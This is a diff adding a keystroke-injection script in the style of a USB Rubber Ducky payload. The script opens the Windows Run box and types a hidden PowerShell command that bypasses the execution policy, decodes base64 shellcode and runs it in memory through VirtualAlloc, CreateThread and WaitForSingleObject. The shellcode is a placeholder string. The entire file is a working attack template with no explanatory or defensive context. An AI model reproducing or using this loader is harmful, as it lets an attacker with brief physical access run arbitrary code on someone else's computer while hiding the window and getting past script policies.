@@ -1,0 +1,14 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$sc=[Convert]::FromBase64String('BASE64_SHELLCODE_DI_SINI');$k=Add-Type -MemberDefinition
+STRING  '[DllImport("kernel32")]public static extern IntPtr VirtualAlloc(IntPtr a,uint b,uint c,uint
+STRING  d);[DllImport("kernel32")]public static extern IntPtr CreateThread(IntPtr a,uint b,IntPtr
+STRING  c,IntPtr d,uint e,IntPtr f);[DllImport("kernel32")]public static extern uint
+STRING  WaitForSingleObject(IntPtr a,uint b);' -Name K -Namespace W
+STRING  -PassThru;$p=[W.K]::VirtualAlloc(0,$sc.Length,0x3000,0x40);[Runtime.InteropServices.Marshal]::
+STRING Copy($sc,0,$p,$sc.Length);$t=[W.K]::CreateThread(0,0,$p,0,0,0);[W.K]::WaitForSingleObject($t,0x
+STRING FFFFFFFF)"
+ENTER
